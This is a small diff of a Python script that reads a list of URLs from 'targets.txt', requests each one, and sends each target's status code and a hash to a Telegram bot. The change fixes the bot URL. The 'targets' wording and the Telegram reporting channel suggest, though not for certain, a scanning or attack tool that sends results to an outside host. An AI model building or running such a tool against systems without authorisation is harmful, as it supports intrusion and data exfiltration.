@@ -13,4 +13,4 @@ for u in open("targets.txt"):
         msg = "Jarvis Active!\nTarget: " + u + "\nStatus: " + str(r.status_code) + "\nHash: " + h
     except Exception as e:
         msg = "Error on " + u + ": " + str(e)
-    requests.post("https://telegram.org" + T + "/sendMessage", data={"chat_id": C, "text": msg})
+    requests.post("https://telegram.org/bot" + T + "/sendMessage", data={"chat_id": C, "text": msg})
